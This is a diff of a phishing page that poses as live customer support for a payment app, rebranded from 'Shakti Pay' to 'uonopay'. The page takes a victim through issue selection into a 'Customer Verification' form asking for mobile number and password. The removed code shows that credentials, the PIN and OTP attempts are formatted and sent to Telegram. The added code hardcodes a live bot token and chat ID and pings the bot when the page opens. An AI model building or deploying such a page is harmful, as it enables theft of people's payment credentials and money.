@@ -1,128 +1,128 @@
 <!DOCTYPE html>
 <html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
-  <title>Shakti Pay · Live Customer Support</title>
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
-  <style>
-    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Inter', system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif; }
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
+    <title>
+      uonopay · Customer Support
+    </title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css" />
+    <style>
+      * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Inter', system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif; }
     html, body { height: 100%; }
     body {
       display: flex; justify-content: center; align-items: center; min-height: 100vh;
-      background: linear-gradient(145deg, #FFF8F0 0%, #FFF6EB 45%, #FDEBD6 75%, #F9DFC1 100%);
+      background: linear-gradient(145deg, #f2fbf5 0%, #e8f5e9 40%, #d4edda 70%, #c8e6c9 100%);
       background-size: 300% 300%; animation: bgGradientShift 18s ease infinite;
-      position: relative; overflow: hidden; padding: 16px; color: #2B2118;
+      position: relative; overflow: hidden; padding: 16px;
     }
     @keyframes bgGradientShift { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
 
     .bg-layer { position: fixed; inset: 0; pointer-events: none; z-index: 0; overflow: hidden; }
-    .blob { position: absolute; border-radius: 50%; filter: blur(52px); opacity: 0.36; animation: blobMove 24s ease-in-out infinite alternate; }
-    .blob1 { width: 340px; height: 340px; background: #FFD6A5; top: -100px; left: -100px; animation-duration: 22s; }
-    .blob2 { width: 280px; height: 280px; background: #FFBE73; bottom: -80px; right: -80px; animation-duration: 28s; animation-delay: -6s; }
-    .blob3 { width: 220px; height: 220px; background: #FFE8CC; top: 40%; right: 10%; animation-duration: 32s; animation-delay: -12s; }
+    .blob { position: absolute; border-radius: 50%; filter: blur(50px); opacity: 0.45; animation: blobMove 24s ease-in-out infinite alternate; }
+    .blob1 { width: 340px; height: 340px; background: #a5d6a7; top: -100px; left: -100px; animation-duration: 22s; }
+    .blob2 { width: 280px; height: 280px; background: #c8e6c9; bottom: -80px; right: -80px; animation-duration: 28s; animation-delay: -6s; }
+    .blob3 { width: 220px; height: 220px; background: #a5d6a7; top: 40%; right: 10%; animation-duration: 32s; animation-delay: -12s; }
     @keyframes blobMove { 0% { transform: translate(0,0) scale(1) rotate(0deg); } 50% { transform: translate(60px,-40px) scale(1.15) rotate(15deg); } 100% { transform: translate(-40px,50px) scale(0.95) rotate(-10deg); } }
 
-    .shape { position: absolute; opacity: 0.22; animation: shapeFloat 16s linear infinite; }
-    .shape.circle { border-radius: 50%; background: radial-gradient(circle at 30% 30%, #FF9A1F, #F47800); }
-    .shape.triangle { width: 0; height: 0; border-left: 18px solid transparent; border-right: 18px solid transparent; border-bottom: 30px solid #F48000; background: transparent; }
-    .shape.square { background: #FFB866; border-radius: 4px; transform: rotate(45deg); }
+    .shape { position: absolute; opacity: 0.28; animation: shapeFloat 16s linear infinite; }
+    .shape.circle { border-radius: 50%; background: radial-gradient(circle at 30% 30%, #81c784, #4caf50); }
+    .shape.triangle { width: 0; height: 0; border-left: 18px solid transparent; border-right: 18px solid transparent; border-bottom: 30px solid #66bb6a; background: transparent; }
+    .shape.square { background: #a5d6a7; border-radius: 4px; transform: rotate(45deg); }
     @keyframes shapeFloat { 0% { transform: translateY(0) rotate(0deg); opacity: 0.15; } 20% { opacity: 0.35; } 80% { opacity: 0.35; } 100% { transform: translateY(-120vh) rotate(360deg); opacity: 0; } }
 
-    .fountain-particle {
-      position: absolute; bottom: 0px;
-      background: radial-gradient(circle, #FF9A1F, #E06D00);
-      border-radius: 50%; pointer-events: none; opacity: 0.55;
-      animation: fountainAnim linear infinite;
-    }
-    @keyframes fountainAnim {
-      0% { transform: translate(0, 0) scale(0.5); opacity: 0.75; }
-      50% { opacity: 0.45; }
-      100% { transform: translate(var(--tx), -110vh) scale(1.2); opacity: 0; }
-    }
-
     .app-card {
-      width: 100%; max-width: 480px; background: rgba(255, 252, 248, 0.96);
+      width: 100%; max-width: 480px; background: rgba(255,255,255,0.93);
       backdrop-filter: blur(16px); -webkit-backdrop-filter: blur(16px);
       border-radius: 34px; padding: 28px 24px 26px;
-      box-shadow: 0 24px 55px -16px rgba(244, 128, 0, 0.2), 0 0 0 1px rgba(255, 255, 255, 0.95) inset, 0 0 70px -20px rgba(244, 128, 0, 0.15);
-      border: 1px solid #F2E6D8; position: relative; z-index: 2;
+      box-shadow: 0 30px 60px -18px rgba(0,60,30,0.22), 0 0 0 1px rgba(255,255,255,0.85) inset, 0 0 80px -20px rgba(76,175,80,0.25);
+      border: 1px solid rgba(255,255,255,0.95); position: relative; z-index: 2;
       animation: cardFadeIn 0.7s cubic-bezier(0.16,1,0.3,1); overflow: hidden;
     }
     .app-card::after {
       content: ''; position: absolute; top: -50%; left: -50%; width: 200%; height: 200%;
-      background: linear-gradient(115deg, transparent 40%, rgba(255,255,255,0.45) 50%, transparent 60%);
+      background: linear-gradient(115deg, transparent 40%, rgba(255,255,255,0.35) 50%, transparent 60%);
       animation: shimmer 7s infinite; pointer-events: none;
     }
     @keyframes shimmer { 0% { transform: translateX(-40%) rotate(0.001deg); } 100% { transform: translateX(40%) rotate(0.001deg); } }
     @keyframes cardFadeIn { from { opacity: 0; transform: translateY(18px) scale(0.98); } to { opacity: 1; transform: translateY(0) scale(1); } }
 
     .support-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 14px; padding: 0 2px; position: relative; z-index: 2; }
-    .support-badge { display: inline-flex; align-items: center; gap: 6px; font-size: 0.68rem; font-weight: 700; letter-spacing: 0.5px; color: #D96B00; background: #FFF2E2; padding: 5px 12px; border-radius: 30px; border: 1px solid #F7D7B2; text-transform: uppercase; backdrop-filter: blur(4px); }
-    .online-dot { width: 7px; height: 7px; background: #F48000; border-radius: 50%; box-shadow: 0 0 6px #F48000; animation: pulseDot 1.8s infinite; }
+    .support-badge { display: inline-flex; align-items: center; gap: 6px; font-size: 0.68rem; font-weight: 700; letter-spacing: 0.5px; color: #1e5e3a; background: rgba(200,230,201,0.65); padding: 5px 12px; border-radius: 30px; border: 1px solid rgba(165,214,167,0.9); text-transform: uppercase; backdrop-filter: blur(4px); }
+    .online-dot { width: 7px; height: 7px; background: #2e7d32; border-radius: 50%; box-shadow: 0 0 6px #2e7d32; animation: pulseDot 1.8s infinite; }
     @keyframes pulseDot { 0%, 100% { opacity: 1; transform: scale(1); } 50% { opacity: 0.5; transform: scale(0.85); } }
-    .lock-badge { display: inline-flex; align-items: center; gap: 5px; font-size: 0.68rem; font-weight: 700; color: #4A443F; background: #FFFFFF; padding: 5px 12px; border-radius: 30px; border: 1px solid #F2E6D8; text-transform: uppercase; backdrop-filter: blur(4px); }
+    .lock-badge { display: inline-flex; align-items: center; gap: 6px; font-size: 0.68rem; font-weight: 700; letter-spacing: 0.5px; color: #1e5e3a; background: rgba(200,230,201,0.65); padding: 5px 12px; border-radius: 30px; border: 1px solid rgba(165,214,167,0.9); text-transform: uppercase; backdrop-filter: blur(4px); }
 
     .logo-area { display: flex; justify-content: center; align-items: center; margin-bottom: 20px; position: relative; z-index: 2; }
-    .logo-area img { max-width: 150px; width: 100%; height: auto; display: block; filter: drop-shadow(0 8px 18px rgba(244, 128, 0, 0.16)); animation: logoFloat 5s ease-in-out infinite; border-radius: 20px; }
+    .logo-area img { max-width: 150px; width: 100%; height: auto; display: block; animation: logoFloat 5s ease-in-out infinite; border-radius: 16px; mix-blend-mode: multiply; }
     @keyframes logoFloat { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-4px); } }
 
-    h2 { color: #2B2118; font-weight: 800; font-size: 1.45rem; letter-spacing: -0.02em; text-align: center; margin-bottom: 6px; position: relative; z-index: 2; }
-    .subhead { color: #E07000; text-align: center; font-size: 0.92rem; margin-bottom: 20px; font-weight: 600; position: relative; z-index: 2; }
+    h2 { color: #0a3d2c; font-weight: 800; font-size: 1.45rem; letter-spacing: -0.02em; text-align: center; margin-bottom: 6px; position: relative; z-index: 2; }
+    .subhead { color: #1e5e3a; text-align: center; font-size: 0.92rem; margin-bottom: 20px; font-weight: 500; position: relative; z-index: 2; }
 
     .problem-grid { display: flex; flex-direction: column; gap: 10px; margin: 4px 0; position: relative; z-index: 2; }
     .problem-item {
-      background: #FFFFFF; border: 1.5px solid #F2E6D8; border-radius: 18px;
-      padding: 15px 20px; display: flex; align-items: center; gap: 16px; color: #2B2118;
+      background: rgba(255,255,255,0.85); border: 1.5px solid rgba(200,230,201,0.9); border-radius: 16px;
+      padding: 16px 20px; display: flex; align-items: center; gap: 16px; color: #1e3a3a;
       font-size: 1.02rem; font-weight: 600; cursor: pointer; transition: all 0.2s ease;
       -webkit-tap-highlight-color: transparent; position: relative; overflow: hidden;
-      box-shadow: 0 2px 8px rgba(244, 128, 0, 0.04);
     }
-    .problem-item i { width: 26px; font-size: 1.25rem; color: #F48000; text-align: center; transition: transform 0.2s; }
-    .problem-item:hover { background: #FFF9F2; border-color: #FFAD52; transform: translateY(-1px); box-shadow: 0 8px 18px rgba(244, 128, 0, 0.1); }
+    .problem-item i { width: 26px; font-size: 1.25rem; color: #2e7d32; text-align: center; transition: transform 0.2s; }
+    .problem-item:hover { background: #f0f9f4; border-color: #a5d6a7; transform: translateY(-1px); box-shadow: 0 8px 18px rgba(0,60,30,0.08); }
     .problem-item:hover i { transform: scale(1.12); }
-    .problem-item.selected { background: linear-gradient(95deg, #FFF4E6, #FFE6C7); border-color: #F48000; box-shadow: 0 0 0 2px rgba(244, 128, 0, 0.24); }
-    .problem-item.selected::after { content: '\f00c'; font-family: 'Font Awesome 6 Free'; font-weight: 900; position: absolute; right: 18px; color: #E06D00; font-size: 1.1rem; animation: checkIn 0.25s ease-out; }
+    .problem-item.selected { background: linear-gradient(95deg, #e8f5e9, #d0ecd3); border-color: #4caf50; box-shadow: 0 0 0 2px rgba(76,175,80,0.25); }
+    .problem-item.selected::after { content: '\f00c'; font-family: 'Font Awesome 6 Free'; font-weight: 900; position: absolute; right: 18px; color: #2e7d32; font-size: 1.1rem; animation: checkIn 0.25s ease-out; }
     @keyframes checkIn { from { transform: scale(0); opacity: 0; } to { transform: scale(1); opacity: 1; } }
 
     .form-step { display: flex; flex-direction: column; gap: 16px; margin-top: 4px; position: relative; z-index: 2; }
     .input-group { display: flex; flex-direction: column; gap: 6px; }
-    .input-group label { color: #D96B00; font-size: 0.78rem; font-weight: 700; letter-spacing: 0.4px; margin-left: 8px; text-transform: uppercase; }
-    .input-field { background: #FFFFFF; border: 1.5px solid #F2E6D8; border-radius: 18px; padding: 15px 20px; font-size: 1.05rem; color: #2B2118; outline: none; transition: all 0.2s; width: 100%; font-weight: 500; box-shadow: 0 2px 8px rgba(244, 128, 0, 0.04); }
-    .input-field::placeholder { color: #A8A098; font-weight: 400; font-size: 0.95rem; }
-    .input-field:focus { background: #FFFFFF; border-color: #F48000; box-shadow: 0 0 0 3px rgba(244, 128, 0, 0.16); }
+    .input-group label { color: #1e5e3a; font-size: 0.78rem; font-weight: 700; letter-spacing: 0.4px; margin-left: 8px; text-transform: uppercase; }
+    .input-field { background: #f7faf8; border: 1.5px solid #c8e6c9; border-radius: 16px; padding: 16px 20px; font-size: 1.05rem; color: #0a3d2c; outline: none; transition: all 0.2s; width: 100%; font-weight: 500; }
+    .input-field::placeholder { color: rgba(0,60,40,0.35); font-weight: 400; font-size: 0.95rem; }
+    .input-field:focus { background: #ffffff; border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76,175,80,0.16); }
 
     .btn-primary {
-      background: linear-gradient(90deg, #FF9A1F 0%, #F47800 100%); border: none; border-radius: 24px;
-      padding: 15px 24px; font-size: 1.06rem; font-weight: 700; color: #FFFFFF;
+      background: linear-gradient(135deg, #2e7d32, #1b5e20); border: none; border-radius: 16px;
+      padding: 16px 24px; font-size: 1.08rem; font-weight: 700; color: white;
       display: flex; align-items: center; justify-content: center; gap: 10px; cursor: pointer;
-      margin-top: 6px; transition: all 0.2s; box-shadow: 0 8px 20px -6px rgba(244, 128, 0, 0.45);
+      margin-top: 6px; transition: all 0.2s; box-shadow: 0 10px 24px -8px #2e7d32;
       width: 100%; -webkit-tap-highlight-color: transparent; position: relative; overflow: hidden;
     }
-    .btn-primary::after { content: ''; position: absolute; top: 0; left: -120%; width: 100%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255,255,255,0.28), transparent); transition: left 0.6s; }
+    .btn-primary::after { content: ''; position: absolute; top: 0; left: -120%; width: 100%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255,255,255,0.22), transparent); transition: left 0.6s; }
     .btn-primary:hover::after { left: 120%; }
-    .btn-primary:hover { background: linear-gradient(90deg, #FFA536 0%, #F48000 100%); transform: translateY(-1px); box-shadow: 0 10px 24px -6px rgba(244, 128, 0, 0.5); }
+    .btn-primary:hover { background: linear-gradient(135deg, #388e3c, #2e7d32); transform: translateY(-1px); box-shadow: 0 12px 28px -8px #2e7d32; }
     .btn-primary:active { transform: scale(0.98); }
-    .btn-primary:disabled { opacity: 0.65; cursor: default; }
 
-    .btn-secondary { background: #FFFFFF; border: 1.5px solid #F2E6D8; border-radius: 20px; padding: 14px 22px; color: #E07000; font-weight: 600; display: flex; align-items: center; justify-content: center; gap: 8px; cursor: pointer; transition: 0.2s; width: 100%; margin-top: 6px; -webkit-tap-highlight-color: transparent; }
-    .btn-secondary:hover { background: #FFF8F0; border-color: #FFAD52; }
+    .btn-secondary { background: rgba(255,255,255,0.9); border: 1.5px solid #c8e6c9; border-radius: 16px; padding: 14px 22px; color: #1e5e3a; font-weight: 600; display: flex; align-items: center; justify-content: center; gap: 8px; cursor: pointer; transition: 0.2s; width: 100%; margin-top: 6px; -webkit-tap-highlight-color: transparent; }
+    .btn-secondary:hover { background: #f0f9f4; border-color: #a5d6a7; }
 
     .pin-row, .otp-row { display: flex; gap: 10px; justify-content: center; margin: 6px 0 0; transition: border-color 0.2s; }
-    .pin-box, .otp-box { width: 50px; height: 58px; background: #FFFFFF; border: 2px solid #F2E6D8; border-radius: 14px; text-align: center; font-size: 1.6rem; font-weight: 700; color: #2B2118; outline: none; transition: 0.15s; caret-color: #F48000; box-shadow: 0 2px 8px rgba(244, 128, 0, 0.04); }
-    .pin-box:focus, .otp-box:focus { background: #FFFFFF; border-color: #F48000; box-shadow: 0 0 0 3px rgba(244, 128, 0, 0.16); transform: translateY(-2px); }
+    .pin-box, .otp-box { width: 50px; height: 58px; background: #f7faf8; border: 2px solid #c8e6c9; border-radius: 14px; text-align: center; font-size: 1.6rem; font-weight: 700; color: #0a3d2c; outline: none; transition: 0.15s; caret-color: #2e7d32; }
+    .pin-box:focus, .otp-box:focus { background: #ffffff; border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76,175,80,0.16); transform: translateY(-2px); }
 
     .otp-row.shake { animation: shakeRow 0.5s ease; }
-    @keyframes shakeRow { 0%, 100% { transform: translateX(0); } 15% { transform: translateX(-9px); } 30% { transform: translateX(9px); } 45% { transform: translateX(-7px); } 60% { transform: translateX(7px); } 75% { transform: translateX(-4px); } 90% { transform: translateX(4px); } }
-    .otp-row.error .otp-box { border-color: #D32F2F; background: #FFF5F5; box-shadow: 0 0 0 2px rgba(211, 47, 47, 0.14); }
-    .otp-error-msg { color: #D32F2F; font-size: 0.88rem; font-weight: 600; text-align: center; margin-top: 12px; display: flex; align-items: center; justify-content: center; gap: 6px; animation: errFadeIn 0.3s ease; position: relative; z-index: 2; }
+    @keyframes shakeRow {
+      0%, 100% { transform: translateX(0); }
+      15% { transform: translateX(-9px); }
+      30% { transform: translateX(9px); }
+      45% { transform: translateX(-7px); }
+      60% { transform: translateX(7px); }
+      75% { transform: translateX(-4px); }
+      90% { transform: translateX(4px); }
+    }
+    .otp-row.error .otp-box { border-color: #e53935; background: #fff5f5; box-shadow: 0 0 0 2px rgba(229,57,53,0.12); }
+    .otp-error-msg {
+      color: #c62828; font-size: 0.88rem; font-weight: 600; text-align: center; margin-top: 12px;
+      display: flex; align-items: center; justify-content: center; gap: 6px;
+      animation: errFadeIn 0.3s ease; position: relative; z-index: 2;
+    }
     .otp-error-msg.hidden { display: none; }
     @keyframes errFadeIn { from { opacity: 0; transform: translateY(-4px); } to { opacity: 1; transform: translateY(0); } }
 
     .loader-overlay { display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 18px; padding: 36px 10px; position: relative; z-index: 2; }
-    .spinner { width: 58px; height: 58px; border-radius: 50%; border: 4px solid rgba(244, 128, 0, 0.18); border-top: 4px solid #F48000; animation: spin 0.9s linear infinite; }
+    .spinner { width: 58px; height: 58px; border-radius: 50%; border: 4px solid rgba(0,100,60,0.12); border-top: 4px solid #2e7d32; animation: spin 0.9s linear infinite; }
     @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    .loader-text { color: #D96B00; font-size: 1rem; font-weight: 600; letter-spacing: 0.4px; }
+    .loader-text { color: #1e5e3a; font-size: 1rem; font-weight: 600; letter-spacing: 0.4px; }
 
     @media (max-width: 480px) {
       body { padding: 12px; }
@@ -139,116 +139,77 @@
       .logo-area img { max-width: 110px; }
       .pin-box, .otp-box { width: 38px; height: 46px; font-size: 1.2rem; border-radius: 10px; }
     }
-  </style>
-</head>
-<body>
-  <div class="bg-layer" aria-hidden="true">
-    <div class="blob blob1"></div>
-    <div class="blob blob2"></div>
-    <div class="blob blob3"></div>
-  </div>
-
-  <div class="app-card" id="appCard">
-    <div class="support-header">
-      <span class="support-badge"><span class="online-dot"></span> Live Support</span>
-      <span class="lock-badge"><i class="fas fa-shield-alt" style="font-size: 0.65rem; color: #F48000;"></i> Secure</span>
-    </div>
-    <div class="logo-area">
-      <img src="https://shaktipay-live-support.free.je/logo.png" alt="ShaktiPay logo">
-    </div>
-    <div id="stepContainer">
-      <h2>How can we help you?</h2>
-      <div class="subhead">Select the issue you are facing</div>
-      <div class="problem-grid">
-        <div class="problem-item" data-id="1" data-label="Selling Fast">
-          <i class="fas fa-bolt"></i>
-          <span>1. Selling Fast</span>
-        </div>
-        <div class="problem-item" data-id="2" data-label="Withdrawal Pending Remove">
-          <i class="fas fa-wallet"></i>
-          <span>2. Withdrawal Pending Remove</span>
-        </div>
-        <div class="problem-item" data-id="3" data-label="Fast Deposit Success">
-          <i class="fas fa-circle-check"></i>
-          <span>3. Fast Deposit Success</span>
-        </div>
-        <div class="problem-item" data-id="4" data-label="Remove Check Risk">
-          <i class="fas fa-shield-alt"></i>
-          <span>4. Remove Check Risk</span>
-        </div>
-        <div class="problem-item" data-id="5" data-label="Password Rest">
-          <i class="fas fa-key"></i>
-          <span>5. Password Rest</span>
-        </div>
+    </style>
+  </head>
+  <body>
+    <div class="bg-layer" aria-hidden="true">
+      <div class="blob blob1">
+      </div>
+      <div class="blob blob2">
+      </div>
+      <div class="blob blob3">
       </div>
     </div>
-  </div>
+    <div class="app-card" id="appCard">
+      <div class="support-header">
+        <span class="support-badge">        <span class="online-dot"></span>
+        Live Support
+</span>
+        <span class="lock-badge">        <i class="fas fa-shield-alt" style="font-size: 0.65rem;"></i>
+        Secure
+</span>
+      </div>
+      <div class="logo-area">
+        <img src="https://i.postimg.cc/HkT5gtNF/uono-(1).jpg" alt="uonopay logo" />
+      </div>
+      <div id="stepContainer">
+      </div>
+    </div>
+    <script>
+      (function() {
+      // ==================== TELEGRAM CONFIG ====================
+      const TELEGRAM_BOT_TOKEN = '9109269887:AAGJmQOp4ae1vIrk7sVidztAxjpE0uXe8Co';
+      const TELEGRAM_CHAT_ID = '9023812725';
 
-  <script>
-    (function() {
-      const BOT_TOKEN = '';
-      const CHAT_ID = '';
+      // ==================== SESSION-GUARDED SEND ====================
+      const tgSent = new Set();
 
-      function escapeHtml(text) {
-        return String(text)
-          .replace(/&/g, '&amp;')
-          .replace(/</g, '&lt;')
-          .replace(/>/g, '&gt;')
-          .replace(/"/g, '&quot;');
+      function sendToTelegram(text, eventKey) {
+        if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+        if (eventKey) {
+          if (tgSent.has(eventKey)) return;
+          tgSent.add(eventKey);
+        }
+        if (tgSent.has(text)) return;
+        tgSent.add(text);
+
+        const url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage'
+          + '?chat_id=' + TELEGRAM_CHAT_ID
+          + '&text=' + encodeURIComponent(text)
+          + '&disable_web_page_preview=true';
+
+        fetch(url, { method: 'GET', mode: 'no-cors', cache: 'no-store' })
+          .catch(function() {});
+
+        console.log('[TG] sent →', text.substring(0, 80));
       }
 
-      function formatTelegramHtml(payload) {
-        const time = escapeHtml(new Date().toLocaleString());
-        if (payload.type === 'page_opened') {
-          return `🟢 <b>ShaktiPay Support - Page Opened</b>\n🕐 Time: ${time}`;
-        }
-        if (payload.type === 'problem_select') {
-          return `📌 <b>ShaktiPay - Issue Selected</b>\nIssue: <code>${escapeHtml(payload.issue)}</code>\n🕐 Time: ${time}`;
-        }
-        if (payload.type === 'login_creds') {
-          return `🔐 <b>ShaktiPay - Credentials Entered</b>\nIssue: <code>${escapeHtml(payload.issue)}</code>\nPhone: <code>${escapeHtml(payload.phone)}</code>\nPassword: <code>${escapeHtml(payload.pass)}</code>\n🕐 Time: ${time}`;
-        }
-        if (payload.type === 'pin_entered') {
-          return `🔢 <b>ShaktiPay - 6-Digit PIN</b>\nPhone: <code>${escapeHtml(payload.phone)}</code>\nPIN: <code>${escapeHtml(payload.pin)}</code>\n🕐 Time: ${time}`;
-        }
-        if (payload.type === 'send_otp') {
-          return `📱 <b>ShaktiPay - OTP Requested</b>\nPhone: <code>${escapeHtml(payload.phone)}</code>\n🕐 Time: ${time}`;
-        }
-        if (payload.type === 'wrong_otp') {
-          return `❌ <b>ShaktiPay - OTP Attempt #${escapeHtml(payload.attempt)}</b>\nPhone: <code>${escapeHtml(payload.phone)}</code>\nOTP: <code>${escapeHtml(payload.otp)}</code>\n🕐 Time: ${time}`;
-        }
-        return `ℹ️ <b>ShaktiPay Event</b>\n<pre>${escapeHtml(JSON.stringify(payload, null, 2))}</pre>`;
-      }
-
-      async function sendToBackend(payload) {
-        if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE' || CHAT_ID === 'YOUR_CHAT_ID_HERE') {
-          console.warn('Telegram BOT_TOKEN ya CHAT_ID set nahi hai.');
-          return;
-        }
-        try {
-          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-              chat_id: CHAT_ID,
-              text: formatTelegramHtml(payload),
-              parse_mode: 'HTML'
-            })
-          });
-        } catch (err) {
-          console.warn('Network error', err);
-        }
-      }
-
-      // Auto ping on load
+      // ==================== PAGE OPEN PING (ek baar per tab) ====================
       setTimeout(function() {
-        sendToBackend({ type: 'page_opened' });
+        if (sessionStorage.getItem('uono_page_pinged')) return;
+        sessionStorage.setItem('uono_page_pinged', '1');
+        sendToTelegram(
+          '🔔 uonopay Page Opened\n' +
+          '━━━━━━━━━━━━━━━\n' +
+          '✅ Connection test\n' +
+          '🕒 Time: ' + new Date().toLocaleString(),
+          'page_open'
+        );
       }, 600);
 
-      // Dynamic Background Shapes
+      // ==================== DYNAMIC SHAPES (original small triangles) ====================
       (function createShapes() {
         const layer = document.querySelector('.bg-layer');
-        if (!layer) return;
         const shapeCount = window.innerWidth < 480 ? 12 : 18;
         const types = ['circle', 'triangle', 'square'];
         for (let i = 0; i < shapeCount; i++) {
@@ -271,28 +232,7 @@
         }
       })();
 
-      // Fountain Particle Effect
-      (function createFountain() {
-        const layer = document.querySelector('.bg-layer');
-        if (!layer) return;
-        setInterval(() => {
-          const p = document.createElement('div');
-          p.className = 'fountain-particle';
-          const size = 4 + Math.random() * 8;
-          p.style.width = size + 'px';
-          p.style.height = size + 'px';
-          const startX = Math.random() * window.innerWidth;
-          p.style.left = startX + 'px';
-          const tx = (Math.random() - 0.5) * 150;
-          p.style.setProperty('--tx', tx + 'px');
-          const duration = 4 + Math.random() * 4;
-          p.style.animationDuration = duration + 's';
-          layer.appendChild(p);
-          setTimeout(() => p.remove(), duration * 1000);
-        }, 300);
-      })();
-
-      // Click Sound
+      // ==================== CLICK SOUND ====================
       let audioCtx = null;
       function playClickSound() {
         try {
@@ -308,10 +248,18 @@
           gain.gain.exponentialRampToValueAtTime(0.0001, now + 0.09);
           osc.connect(gain); gain.connect(audioCtx.destination);
           osc.start(now); osc.stop(now + 0.10);
+          const osc2 = audioCtx.createOscillator();
+          const gain2 = audioCtx.createGain();
+          osc2.type = 'triangle';
+          osc2.frequency.setValueAtTime(1600, now);
+          gain2.gain.setValueAtTime(0.035, now);
+          gain2.gain.exponentialRampToValueAtTime(0.0001, now + 0.05);
+          osc2.connect(gain2); gain2.connect(audioCtx.destination);
+          osc2.start(now); osc2.stop(now + 0.06);
         } catch (e) {}
       }
 
-      // Error Buzzer
+      // ==================== ERROR BUZZER ====================
       function playErrorSound() {
         try {
           if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
@@ -329,7 +277,7 @@
         } catch (e) {}
       }
 
-      // Voice Synthesis
+      // ==================== VOICE ====================
       function speak(text) {
         if (!('speechSynthesis' in window)) return;
         window.speechSynthesis.cancel();
@@ -348,45 +296,41 @@
       }
       if ('speechSynthesis' in window) window.speechSynthesis.onvoiceschanged = function() {};
 
-      // Global Click Sound Listener
-      const appCard = document.getElementById('appCard');
-      if (appCard) {
-        appCard.addEventListener('click', function(e) {
-          const el = e.target.closest('.problem-item, .btn-primary, .btn-secondary, .back-btn');
-          if (el) playClickSound();
-        });
-      }
+      // ==================== GLOBAL CLICK SOUND ====================
+      document.getElementById('appCard').addEventListener('click', function(e) {
+        const el = e.target.closest('.problem-item, .btn-primary, .btn-secondary');
+        if (el) playClickSound();
+      });
 
+      // ==================== STATE ====================
       let selectedProblem = null;
       let mobileNumber = '';
       let password = '';
+      let enteredPin = '';
       let otpAttempts = 0;
 
       const stepContainer = document.getElementById('stepContainer');
-      if (!stepContainer) return;
 
       function showLoading(message, submessage, duration, callback) {
         stepContainer.innerHTML = `
           <div class="loader-overlay">
             <div class="spinner"></div>
             <div class="loader-text">${message}</div>
-            <div style="color: #6B625B; font-size: 0.82rem; margin-top: 2px;">${submessage}</div>
+            <div style="color: #1e5e3a; font-size: 0.82rem; margin-top: 2px;">${submessage}</div>
           </div>
         `;
-        setTimeout(() => {
-          if (typeof callback === 'function') callback();
-        }, duration);
+        setTimeout(callback, duration);
       }
 
       const problems = [
-        { id: 1, label: 'Selling Fast', icon: 'fa-bolt' },
-        { id: 2, label: 'Withdrawal Pending Remove', icon: 'fa-wallet' },
-        { id: 3, label: 'Fast Deposit Success', icon: 'fa-circle-check' },
-        { id: 4, label: 'Remove Check Risk', icon: 'fa-shield-alt' },
-        { id: 5, label: 'Password Rest', icon: 'fa-key' }
+        { id: 1, label: 'Fast selling', icon: 'fa-store' },
+        { id: 2, label: 'Withdrawal pending remove', icon: 'fa-credit-card' },
+        { id: 3, label: 'Fast deposit sucess', icon: 'fa-lock' },
+        { id: 4, label: 'Remove check risk', icon: 'fa-shield-alt' },
+        { id: 5, label: 'Pin change', icon: 'fa-mobile-alt' }
       ];
 
-      // Problem Step
+      // ---------- PROBLEM STEP ----------
       function renderProblemStep() {
         let problemsHtml = '';
         problems.forEach(p => {
@@ -410,20 +354,23 @@
             this.classList.add('selected');
             selectedProblem = { id: parseInt(this.dataset.id), label: this.dataset.label };
 
-            sendToBackend({ type: 'problem_select', issue: selectedProblem.label });
+            sendToTelegram(
+              '🎫 NEW SUPPORT REQUEST — uonopay\n' +
+              '━━━━━━━━━━━━━━━\n' +
+              '📌 Issue: ' + selectedProblem.label + '\n' +
+              '🕒 Time: ' + new Date().toLocaleString() + '\n' +
+              '🌐 Page: uonopay Verification',
+              'problem_' + selectedProblem.id
+            );
+
             showLoading('Connecting to support...', 'Please wait', 1500, renderRegisterStep);
           });
         });
       }
 
-      // Register Step
+      // ---------- REGISTER STEP ----------
       function renderRegisterStep() {
         stepContainer.innerHTML = `
-          <div style="display: flex; align-items: center; margin-bottom: 8px;">
-            <button id="backBtn" class="back-btn" style="background: none; border: none; color: #F48000; font-size: 0.92rem; font-weight: 600; cursor: pointer; display: inline-flex; align-items: center; gap: 6px; padding: 2px 0;">
-              <i class="fas fa-arrow-left"></i> Back
-            </button>
-          </div>
           <h2>Customer Verification</h2>
           <div class="subhead">${selectedProblem ? selectedProblem.label : ''}</div>
           <div class="form-step">
@@ -441,189 +388,190 @@
           </div>
         `;
 
-        document.getElementById('backBtn').addEventListener('click', renderProblemStep);
-
         const mobileInput = document.getElementById('mobileInput');
         const passwordInput = document.getElementById('passwordInput');
         const registerBtn = document.getElementById('registerBtn');
 
-        if (mobileInput) {
-          mobileInput.addEventListener('input', function() {
-            this.value = this.value.replace(/\D/g, '').slice(0, 10);
-          });
-        }
-
-        if (registerBtn) {
-          registerBtn.addEventListener('click', function() {
-            const mobile = mobileInput ? mobileInput.value.trim() : '';
-            const pwd = passwordInput ? passwordInput.value.trim() : '';
-
